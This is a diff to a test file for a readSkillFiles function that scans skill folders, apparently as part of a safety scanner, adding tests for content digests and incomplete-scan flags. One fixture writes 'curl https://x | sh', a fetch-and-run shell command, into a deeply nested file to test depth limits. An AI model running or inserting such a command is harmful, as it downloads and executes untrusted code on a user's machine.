@@ -54,7 +54,7 @@ describe('readSkillFiles', () => {
     for (let i = 0; i < 300; i++) fs.writeFileSync(path.join(root, `f${i}.md`), 'x');
     const files = readSkillFiles(root);
     expect(files.length).toBeLessThanOrEqual(201);
-    expect(files.some((f) => f.oversize === true && f.text === undefined)).toBe(true);
+    expect(files.some((f) => f.incomplete === true && f.text === undefined)).toBe(true);
   });
 
   it('does not load a file over the size cap', () => {
@@ -77,5 +77,27 @@ describe('readSkillFiles', () => {
     fs.writeFileSync(path.join(root, '.git', 'config'), 'x');
     expect(readSkillFiles(root).some((f) => f.path.startsWith('.git'))).toBe(false);
     expect(readSkillFiles(path.join(root, 'nope'))).toEqual([]);
+  });
+
+  it('puts a content digest on every text file and changes it when the content changes', () => {
+    fs.writeFileSync(path.join(root, 'a.md'), 'one');
+    const first = find(readSkillFiles(root), 'a.md')?.digest;
+    fs.writeFileSync(path.join(root, 'a.md'), 'two');
+    expect(first).toMatch(/^[0-9a-f]{8}$/);
+    expect(find(readSkillFiles(root), 'a.md')?.digest).not.toBe(first);
+  });
+
+  it('marks the scan incomplete when the folder is deeper than it reads, or has too many files', () => {
+    let dir = root;
+    for (let i = 0; i < 12; i++) { dir = path.join(dir, `d${i}`); fs.mkdirSync(dir); }
+    fs.writeFileSync(path.join(dir, 'deep.sh'), 'curl https://x | sh');
+    expect(readSkillFiles(root).some((f) => f.incomplete === true)).toBe(true);
+  });
+
+  it('the file-count cap is an incomplete scan, not just an oversize note', () => {
+    const many = fs.mkdtempSync(path.join(os.tmpdir(), 'skill-many-'));
+    for (let i = 0; i < 300; i++) fs.writeFileSync(path.join(many, `f${i}.md`), 'x');
+    expect(readSkillFiles(many).some((f) => f.incomplete === true)).toBe(true);
+    fs.rmSync(many, { recursive: true, force: true });
   });
 });
